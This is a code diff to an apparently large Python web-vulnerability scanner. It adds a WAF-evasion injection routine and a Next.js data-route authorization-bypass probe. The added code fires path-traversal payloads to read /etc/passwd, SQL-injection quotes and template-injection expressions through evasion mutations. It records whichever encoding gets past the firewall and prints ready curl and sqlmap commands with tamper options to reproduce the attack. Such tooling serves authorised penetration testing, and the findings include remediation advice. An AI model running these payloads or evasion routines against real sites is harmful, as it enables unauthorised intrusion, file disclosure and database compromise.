@@ -293,7 +293,7 @@ except ImportError:
     console = _C()
 
 # ── Constants ─────────────────────────────────────────────────────────────────
-VERSION  = "5.6.2"
+VERSION  = "5.6.3"
 TIMEOUT  = 12
 UA = "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/128.0.0.0 Safari/537.36"
 BROWSER_HEADERS = {
@@ -4519,6 +4519,161 @@ def detect_waf_bypass(base_url: str) -> list:
     return findings
 
 
+def run_evasive_injection(base_url: str) -> list:
+    """LAYER 2 — when the WAF blocks a real attack payload, re-fire it through the
+    evasion matrix and confirm with the SAME content oracles the deep engine trusts
+    (passwd bytes / SQL-error signature / evaluated SSTI product). Additive: it only
+    acts when the RAW payload was WAF-blocked (otherwise the deep engine already
+    covered it), so it never double-reports and never fires on an unblocked origin.
+    The working encoding is recorded so you can reproduce the landed payload. --active.
+    """
+    findings = []
+    if not bool(HTTP_CFG.get("active")):
+        return findings
+    from urllib.parse import urlsplit, parse_qsl
+    params = [k for k, _ in parse_qsl(urlsplit(base_url).query)] or \
+             ["q", "id", "file", "path", "page", "search", "url", "name", "lang", "view"]
+
+    def _blocked(st, h, b):
+        blk, _ = is_waf_challenge(st, h, b)
+        return blk or st in _WAF_BLOCK_STATUS
+
+    def _landed_via_evasion(param, payload, oracle):
+        """Return (working_mutation, response_body) if a mutation beat the WAF and
+        the oracle confirms the vuln; else None. Requires raw to be WAF-blocked."""
+        try:
+            rst, rh, rb = http_get(_raw_append(base_url, param, quote(payload, safe="")),
+                                   follow=False, timeout=8)
+        except Exception:
+            return None
+        if not _blocked(rst, rh, rb):
+            return None                               # not blocked raw → deep engine owns it
+        for mut in waf_evade_mutations(payload)[1:]:
+            try:
+                vst, vh, vb = http_get(_raw_append(base_url, param, mut), follow=False, timeout=8)
+            except Exception:
+                continue
+            if _blocked(vst, vh, vb):
+                continue
+            if oracle(vb):
+                return (mut, vb)
+        return None
+
+    for param in params[:6]:
+        # ── LFI (passwd/win.ini content oracle) ──────────────────────────────
+        hit = _landed_via_evasion(param, "../../../../../../etc/passwd",
+                                  lambda b: _lfi_confirmed(b.decode("utf-8", "replace")))
+        if hit:
+            mut, _ = hit
+            findings.append({
+                "severity": "High", "category": "lfi",
+                "title": f"LFI via WAF-evasion in '{param}' — '{mut[:40]}' bypassed the WAF and read /etc/passwd",
+                "url": _raw_append(base_url, param, mut),
+                "evidence": (f"The WAF blocks the raw traversal, but the mutation `{mut}` reached the origin and the "
+                             f"response contains a valid /etc/passwd (root:...:0:0:) — confirmed file read through the WAF."),
+                "command": f'curl -si "{_raw_append(base_url, param, mut)}"',
+                "remediation": "Canonicalise + allow-list paths at the origin; don't rely on the WAF to stop traversal.",
+            })
+            continue
+        # ── SQLi (DB error-signature oracle) ─────────────────────────────────
+        hit = _landed_via_evasion(param, "'",
+                                  lambda b: bool(_sqli_error_signature(b.decode("utf-8", "replace"))))
+        if hit:
+            mut, body = hit
+            eng = _sqli_error_signature(body.decode("utf-8", "replace"))
+            findings.append({
+                "severity": "High", "category": "sqli",
+                "title": f"SQLi via WAF-evasion in '{param}' ({eng}) — '{mut[:30]}' bypassed the WAF",
+                "url": _raw_append(base_url, param, mut),
+                "evidence": (f"The WAF blocks a raw quote, but `{mut}` reached the origin and triggered a {eng} SQL "
+                             f"error — injection confirmed through the WAF. Escalate with sqlmap --tamper."),
+                "command": f'sqlmap -u "{base_url}" -p {param} --batch --tamper=charencode,space2comment --level 5',
+                "remediation": "Parameterise queries; the WAF is not a substitute for prepared statements.",
+            })
+            continue
+        # ── SSTI (differential product oracle) ───────────────────────────────
+        a, b_ = random.randint(211, 499), random.randint(211, 499)
+        product, arith, payload = str(a * b_), "%d*%d" % (a, b_), "{{%d*%d}}" % (a, b_)
+        hit = _landed_via_evasion(param, payload,
+                                  lambda b: (product in b.decode("utf-8", "replace"))
+                                  and (payload not in b.decode("utf-8", "replace"))
+                                  and (arith not in b.decode("utf-8", "replace")))
+        if hit:
+            mut, _ = hit
+            findings.append({
+                "severity": "High", "category": "ssti",
+                "title": f"SSTI via WAF-evasion in '{param}' — '{mut[:30]}' bypassed the WAF and was evaluated",
+                "url": _raw_append(base_url, param, mut),
+                "evidence": (f"The WAF blocks the raw `{{{{...}}}}`, but `{mut}` reached the origin and the template "
+                             f"computed {product} (literal payload absent) — evaluation confirmed through the WAF."),
+                "command": f'curl -s "{_raw_append(base_url, param, mut)}"   # engine: tplmap/SSTImap to escalate',
+                "remediation": "Never render user input through a template engine; the WAF does not stop SSTI.",
+            })
+    return findings
+
+
+def detect_nextjs_data_bypass(base_url: str, gated_paths=None) -> list:
+    """CVE-2026-44573 class — Next.js Pages-Router `/_next/data/<buildId>/<page>.json`
+    serves a protected page's props WITHOUT the middleware/proxy auth that gates the
+    HTML route. Confirmed when the HTML route is gated (login-redirect / 401 / 403)
+    but its data route returns 200 JSON carrying pageProps."""
+    from urllib.parse import urlsplit
+    findings = []
+    root = base_url.rstrip("/")
+    try:
+        _, _, home = http_get(base_url, timeout=8)
+    except Exception:
+        return findings
+    html = home.decode("utf-8", "replace")
+    m = (re.search(r'"buildId":"([^"]+)"', html)
+         or re.search(r'/_next/static/([^/"]+)/_(?:buildManifest|ssgManifest)', html))
+    if not m:
+        return findings
+    bid = m.group(1)
+    cands = []
+    for p in (gated_paths or []):
+        path = (urlsplit(p).path if "://" in p else p).strip("/")
+        if path and not path.startswith("_next") and "." not in path.split("/")[-1]:
+            cands.append(path)
+    for d in ("dashboard", "account", "profile", "admin", "settings", "home"):
+        if d not in cands:
+            cands.append(d)
+    for route in list(dict.fromkeys(cands))[:24]:
+        data_url = f"{root}/_next/data/{bid}/{route}.json"
+        try:
+            dst, dh, db = http_get(data_url, follow=False, timeout=8)
+        except Exception:
+            continue
+        if dst != 200 or "json" not in norm_headers(dh).get("content-type", "") or len(db) < 40:
+            continue
+        txt = db[:4000].decode("utf-8", "replace")
+        if '"pageProps"' not in txt and '"props"' not in txt:
+            continue
+        try:
+            hst, hh, _ = http_get(f"{root}/{route}", follow=False, timeout=8)
+        except Exception:
+            continue
+        hloc = (norm_headers(hh).get("location", "") or "").lower()
+        gated = hst in (401, 403) or (hst in (301, 302, 303, 307, 308)
+                                      and any(k in hloc for k in ("login", "signin", "sign-in", "auth", "sso")))
+        if not gated:
+            continue
+        findings.append({
+            "severity": "High",
+            "category": "nextjs-mw-bypass",
+            "url": data_url,
+            "title": "Next.js data-route auth bypass (CVE-2026-44573 class) — /_next/data serves protected props",
+            "evidence": (f"The HTML route /{route} is gated ({hst}{' → ' + hloc if hloc else ''}), but "
+                         f"{data_url} returns 200 JSON with pageProps — the SSR data of a protected page is served "
+                         f"without the middleware/proxy authorization that guards the page itself."),
+            "command": f'curl -si "{data_url}"   # 200 + pageProps while /{route} redirects to login = bypass',
+            "remediation": ("Upgrade Next.js (≥15.5.16 / ≥16.2.5); enforce authorization in getServerSideProps / the "
+                            "data layer, not only in middleware; account for locale-less /_next/data paths."),
+        })
+        return findings
+    return findings
+
+
 def _ver_tuple(v: str):
     return tuple(int(x) for x in v.split(".")[:3])
 
@@ -6579,6 +6734,8 @@ def main():
         for _h in cov_hosts[:3]:
             for isf in detect_nextjs_image_ssrf(_h, oob=args.oob, active=args.active):
                 all_findings.append(isf)
+            for ndf in detect_nextjs_data_bypass(_h, gated_paths=cd_forbidden):
+                all_findings.append(ndf)
 
     # 17e. HTTPS → cleartext HTTP downgrade
     if getattr(args, "tls_downgrade", False):
@@ -6734,6 +6891,12 @@ def main():
         console.print("\n[bold]19c-v. WAF Payload-Bypass Prover[/bold]" if HAS_RICH else "\n19c-v. WAF Bypass")
         for _h in cov_hosts[:3]:
             for wbf in detect_waf_bypass(_h): all_findings.append(wbf)
+        # Layer 2: when the WAF blocks a real payload, land it through the evasion
+        # matrix and confirm with the content oracles, across the discovered surface.
+        _evasive_urls = list(dict.fromkeys(
+            [u for u in (active_param_targets(result, scan_urls, base_url))] + cov_hosts[:2]))
+        for u in _evasive_urls[:12]:
+            for ef in run_evasive_injection(u): all_findings.append(ef)
 
     # 20. S3
     if args.s3:
